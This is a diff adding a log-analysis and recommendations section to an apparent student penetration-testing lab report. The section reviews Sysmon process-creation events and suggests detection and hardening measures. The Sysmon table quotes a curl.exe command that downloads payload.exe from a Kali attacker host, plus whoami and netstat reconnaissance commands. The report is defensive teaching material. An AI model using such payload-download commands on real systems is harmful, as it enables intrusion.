@@ -358,3 +358,71 @@ vssadmin list shadows
 ```
 
 [SCREENSHOT: output confirming shadow copy exists via the SYSTEM-level session]
+
+# 8. Phase 5 — Log Analysis and Detection Review (10 pts)
+
+## 8.1 Sysmon Event ID 1 Findings
+
+I reviewed the Windows Sysmon Operational logs in Event Viewer and filtered for Event ID 1 to identify process creation activity. These logs recorded executed commands, timestamps, parent processes, and the user accounts responsible.
+
+| Timestamp (UTC) | Process | Parent Process | Command Line |
+|---|---|---|---|
+| 10/7/2026 11:14:05 PM | curl.exe | Not shown | `curl.exe -o "C:\Users\champuser\downloads\payload.exe" http://10.0.17.44:8000/payload.exe` |
+| 10/7/2026 11:32:57 PM | cmd.exe | Not shown | `cmd.exe /c whoami /groups` |
+| 10/6/2026 1:12:53 AM | whoami.exe | Not shown | `"C:\Windows\system32\whoami.exe" /all` |
+| 9/30/2026 10:06:47 PM | NETSTAT.EXE | cmd.exe | `netstat -an` |
+| 9/30/2026 3:19:27 AM | cmd.exe | powershell.exe | `C:\Windows\system32\cmd.exe` |
+| 9/30/2026 3:21:56 AM | TrustedInstaller.exe | services.exe | `C:\Windows\servicing\TrustedInstaller.exe` |
+
+**Note:** Timestamps above are taken from the Sysmon `UtcTime` fields. Some parent processes were not visible in the screenshots.
+
+### Observations
+
+- **curl.exe:** Recorded downloading `payload.exe` from the Kali machine at `10.0.17.44:8000` into the Windows user's Downloads folder.
+- **cmd.exe:** Logged execution of `whoami /groups`, which identifies the security groups associated with the current user.
+- **whoami.exe:** Captured the `/all` argument, which gathers detailed information about the current account, including privileges and group memberships.
+- **NETSTAT.EXE:** Recorded `netstat -an`, displaying active connections and listening ports using numerical addresses.
+- **PowerShell and CMD:** Sysmon showed `powershell.exe` launching `cmd.exe`, demonstrating how parent-child process relationships can help identify command execution chains.
+- **TrustedInstaller.exe:** Captured a legitimate Windows servicing process launched by `services.exe`. This provides an example of normal system activity appearing alongside potentially suspicious events.
+
+---
+
+## 8.2 Detection Coverage Analysis
+
+Sysmon Event ID 1 successfully captured several activities performed during the lab. The logs provide useful information about command execution, but not every recorded process is necessarily malicious.
+
+### Likely Flagged
+
+- **Executable Download:** The `curl.exe` command downloaded a Windows executable from `10.0.17.44:8000` into the Downloads directory. Security monitoring tools could flag this because executable downloads from network sources may indicate payload delivery.
+
+- **User and Privilege Enumeration:** Commands such as `whoami /all` and `whoami /groups` can reveal account privileges and security group memberships. These are legitimate administrative commands, but they can also be used during post-exploitation reconnaissance.
+
+- **Suspicious Process Relationships:** The logs show PowerShell launching CMD. Monitoring parent-child process activity can help identify unusual execution chains, especially when combined with suspicious command-line arguments.
+
+### Less Likely to Be Flagged
+
+- **NETSTAT.EXE:** Running `netstat -an` is common for troubleshooting network connections. By itself, this command may not generate a security alert.
+
+- **TrustedInstaller.exe:** This is a legitimate Windows component used for system servicing. Its execution under `services.exe` is generally expected behavior.
+
+- **Built-in Windows Commands:** Commands like `whoami`, `netstat`, and `cmd` are commonly used by administrators. Because they have legitimate purposes, detection tools may not flag them unless other suspicious activity occurs around the same time.
+
+Overall, Sysmon captured useful process creation details, including exact command lines and parent processes. However, recording an event does not necessarily mean a security alert was triggered.
+
+---
+
+## 8.3 Suggested Improvement
+
+- **Detection Logic Improvement:** Configure SIEM or EDR correlation rules to identify multiple reconnaissance commands executed within a short period. Monitoring unusual parent-child process relationships and executable downloads into user directories could help detect suspicious activity earlier.
+
+- **Logging Improvement:** Enable PowerShell Script Block Logging and maintain detailed Sysmon process creation logs. This would provide better visibility into scripts, command execution, and potential post-exploitation behavior.
+
+---
+
+# 9. Recommendations
+
+1. **Strengthen Authentication and Remote Access:** Require multi-factor authentication for remote access and administrative accounts. This reduces the risk of unauthorized access using compromised credentials.
+
+2. **Restrict Unauthorized Execution:** Use Windows Defender Application Control or AppLocker to limit execution of unapproved applications, especially executables launched from user-writable directories such as Downloads. Review administrative privileges and UAC settings to reduce opportunities for privilege escalation.
+
+3. **Improve Network Monitoring and PowerShell Auditing:** Restrict unnecessary outbound network connections and monitor suspicious downloads or transfers. Enable PowerShell Script Block Logging and review Sysmon events to help identify reconnaissance, suspicious process execution, and potential data exfiltration.
